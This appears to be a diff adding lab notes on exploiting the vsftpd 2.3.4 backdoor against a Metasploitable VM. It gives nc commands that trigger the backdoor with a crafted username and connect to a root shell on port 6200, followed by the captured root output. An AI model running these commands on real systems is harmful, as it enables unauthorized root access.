@@ -1,0 +1,22 @@
+# vsftpd 2.3.4 Backdoor Shell
+
+Command sequence:
+1. Trigger backdoor via crafted username:
+   ```
+   printf "USER test:)\nPASS whatever\n" | nc -nv 192.168.100.227 21
+   ```
+2. Connect to spawned shell on 6200/tcp:
+   ```
+   nc -nv 192.168.100.227 6200
+   ```
+3. Captured output:
+   ```
+   id
+   uid=0(root) gid=0(root)
+   uname -a && whoami && hostname && pwd
+   Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux
+   root
+   metasploitable
+   /
+   ```
+
